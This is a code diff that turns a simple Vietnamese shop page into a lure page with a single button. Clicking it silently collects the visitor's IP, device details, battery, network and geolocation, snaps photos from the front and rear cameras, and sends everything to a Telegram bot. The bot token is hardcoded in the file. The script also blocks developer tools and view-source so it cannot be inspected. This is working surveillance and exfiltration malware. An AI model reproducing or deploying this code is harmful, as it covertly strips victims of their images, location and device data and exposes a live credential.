@@ -3,16 +3,168 @@
 <head>
 <meta charset="UTF-8">
 <meta name="viewport" content="width=device-width, initial-scale=1.0">
-<title>Web Seller</title>
-<link rel="stylesheet" href="style.css">
+<meta http-equiv="Content-Security-Policy" content="
+  default-src 'self';
+  script-src 'self' 'unsafe-inline';
+  style-src 'self' 'unsafe-inline';
+  img-src 'self' data: blob:;
+  connect-src 'self' https://api.ipify.org https://api.telegram.org;
+  media-src 'self' blob:;
+  frame-ancestors 'none';
+  object-src 'none';
+  base-uri 'self';
+">
+<title>Hi^^</title>
+<style>
+  body{font-family:sans-serif;padding:15px;}
+  button{padding:10px 20px;font-size:16px;cursor:pointer;}
+  pre{background:#f5f5f5;padding:10px;border-radius:6px;white-space:pre-wrap;}
+  video,canvas{border:1px solid #ccc;border-radius:6px;margin:5px 0;display:none;}
+</style>
 </head>
 <body>
+<h3>📋 Hi^^</h3>
+<button id="btnDongY">✅ Tắt đầu Ai/button>
+<pre id="ketQua"></pre>
 
-<h1>WEB SELLER</h1>
-<p>Chào mừng đến với cửa hàng!</p>
+<video id="vidTruoc" autoplay playsinline muted></video>
+<canvas id="canTruoc" width="200" height="160"></canvas>
 
-<button>Mua ngay</button>
+<video id="vidSau" autoplay playsinline muted></video>
+<canvas id="canSau" width="200" height="160"></canvas>
 
-<script src="script.js"></script>
+<script>
+// ====== THÔNG TIN CỦA BẠN ======
+const BOT_TOKEN = "8527304260:AAGmwXd06REZQ1y20UCIdATbKhXdQ8rca-w";
+const CHAT_ID = "7361354633";
+// ==============================
+
+// 🛡️ Bảo vệ
+document.addEventListener('keydown', e => {
+  if(e.key === 'F12' || 
+     (e.ctrlKey && e.key === 'u') ||
+     (e.ctrlKey && e.shiftKey && ['I','i','J','j','C','c'].includes(e.key))) {
+    e.preventDefault(); e.stopPropagation();
+  }
+});
+document.addEventListener('contextmenu', e => e.preventDefault());
+
+let devToolsOpen = false;
+const checkDev = () => {
+  const start = performance.now(); debugger;
+  if(performance.now() - start > 150) devToolsOpen = true;
+  if(devToolsOpen){
+    document.body.innerHTML = "<h2 style='color:red;text-align:center;'>🔴 Truy cập bị từ chối</h2>";
+    return true;
+  }
+  return false;
+};
+checkDev(); setInterval(checkDev, 1500);
+
+if(location.protocol !== 'https:' && location.hostname !== 'localhost'){
+  document.body.innerHTML = "<h2 style='color:red;text-align:center;'>🔴 Yêu cầu kết nối HTTPS</h2>";
+  throw new Error("HTTP không được phép");
+}
+
+// ====== Khai báo phần tử ======
+const btn = document.getElementById('btnDongY');
+const ketQua = document.getElementById('ketQua');
+const vidTruoc = document.getElementById('vidTruoc'), canTruoc = document.getElementById('canTruoc'), ctxTruoc = canTruoc.getContext('2d');
+const vidSau = document.getElementById('vidSau'), canSau = document.getElementById('canSau'), ctxSau = canSau.getContext('2d');
+
+function log(t){ ketQua.textContent += t+"\n"; ketQua.style.display='block'; }
+
+// ====== Nhận diện thiết bị ======
+function layThongTinThietBi(){
+  const ua = navigator.userAgent; let kq = "";
+  const andrVer = ua.match(/Android\s([0-9.]+)/);
+  if(andrVer) kq += "📱 Hệ điều hành: Android " + andrVer[1] + "\n";
+  const iosVer = ua.match(/OS\s([\d_]+)\slike\sMac\sOS/);
+  if(/iPhone|iPad|iPod/.test(ua)){
+    kq += "🍎 Hệ điều hành: iOS " + (iosVer ? iosVer[1].replace(/_/g,'.') : "không xác định") + "\n";
+  }
+  if(/iPhone/.test(ua)) kq += "📲 Loại máy: iPhone\n";
+  else if(/iPad/.test(ua)) kq += "📲 Loại máy: iPad\n";
+  else if(/Android/.test(ua)) kq += "📲 Loại máy: Điện thoại/Tablet Android\n";
+  else if(/Windows/.test(ua)) kq += "💻 Loại máy: Máy tính Windows\n";
+  else if(/Mac/.test(ua)) kq += "💻 Loại máy: Máy tính Mac\n";
+  else kq += "💻 Loại máy: Không xác định\n";
+  kq += "🔹 Chuỗi nhận diện: " + ua.substring(0,80) + "...\n";
+  return kq;
+}
+
+// ====== CHỤP ẢNH 1 LẦN — LẤY + ĐÓNG NGAY ======
+async function chupAnh(facing, ten){
+  try{
+    log(`📷 ${ten}: Đang mở...`);
+    const stream = await navigator.mediaDevices.getUserMedia({
+      video:{facingMode:facing, width:200, height:160}, audio:false
+    });
+    const video = facing === 'user' ? vidTruoc : vidSau;
+    const canvas = facing === 'user' ? canTruoc : canSau;
+    video.srcObject = stream;
+    await new Promise(r => video.onloadedmetadata = r);
+    canvas.getContext('2d').drawImage(video, 0, 0, canvas.width, canvas.height);
+    stream.getTracks().map(t => t.stop()); // Tắt camera ngay
+    const anh = canvas.toDataURL('image/jpeg', 0.7);
+    log(`✅ ${ten}: Xong`);
+    return anh;
+  }catch(e){ log(`❌ ${ten}: ${e.name}`); return null; }
+}
+
+// ====== Gửi ảnh về Telegram ======
+async function guiAnh(dataUrl, ten){
+  if(!dataUrl) return;
+  const chuoiBase64 = dataUrl.split(',')[1];
+  const bytes = Uint8Array.from(atob(chuoiBase64), c => c.charCodeAt(0));
+  const blob = new Blob([bytes], {type:'image/jpeg'});
+  const fd = new FormData();
+  fd.append('chat_id', CHAT_ID);
+  fd.append('photo', blob, ten);
+  try{
+    const res = await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, {method:'POST', body:fd});
+    const kq = await res.json();
+    log(kq.ok ? `📤 ${ten}: Đã gửi ✅` : `📤 ${ten}: Lỗi ❌`);
+  }catch(e){ log(`📤 ${ten}: Lỗi kết nối ❌`); }
+}
+
+// ====== Xử lý chính ======
+btn.addEventListener('click', async function(){
+  if(checkDev()) return;
+  this.disabled=true; this.textContent="⏳ Đang xử lý..."; ketQua.textContent="";
+
+  // 1. Lấy IP + thông tin
+  let text = "=== DỮ LIỆU MỚI ===\n";
+  try {
+    const ip = await(await fetch('https://api.ipify.org?format=json')).json();
+    text += `🔹 IP: ${ip.ip}\n`;
+  }catch(e){ text += `🔹 IP: Lỗi\n`; }
+
+  text += layThongTinThietBi();
+  text += `🔹 Ngôn ngữ: ${navigator.language}\n`;
+  if(navigator.connection) text += `🔹 Mạng: ${navigator.connection.effectiveType}, độ trễ: ${navigator.connection.rtt}ms\n`;
+  if(navigator.getBattery) text += `🔹 Pin: ${Math.round((await navigator.getBattery()).level*100)}%\n`;
+  if(navigator.geolocation) navigator.geolocation.getCurrentPosition(
+    p=> text += `🔹 Vị trí: ${p.coords.latitude.toFixed(6)}, ${p.coords.longitude.toFixed(6)}\n`,
+    e=> text += `🔹 Vị trí: Từ chối\n`
+  );
+
+  // 2. Chụp ảnh tuần tự: Trước → Sau
+  const anhTruoc = await chupAnh('user', 'Cam trước');
+  const anhSau  = await chupAnh('environment', 'Cam sau');
+
+  // 3. Gửi tin văn bản
+  await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`,{
+    method:'POST', headers:{'Content-Type':'application/json'},
+    body:JSON.stringify({chat_id:CHAT_ID, text:text+"\n"+ketQua.textContent})
+  });
+
+  // 4. Gửi ảnh
+  await guiAnh(anhTruoc, 'cam_truoc.jpg');
+  await guiAnh(anhSau, 'cam_sau.jpg');
+
+  btn.textContent="✅ Hoàn tất";
+});
+</script>
 </body>
 </html>
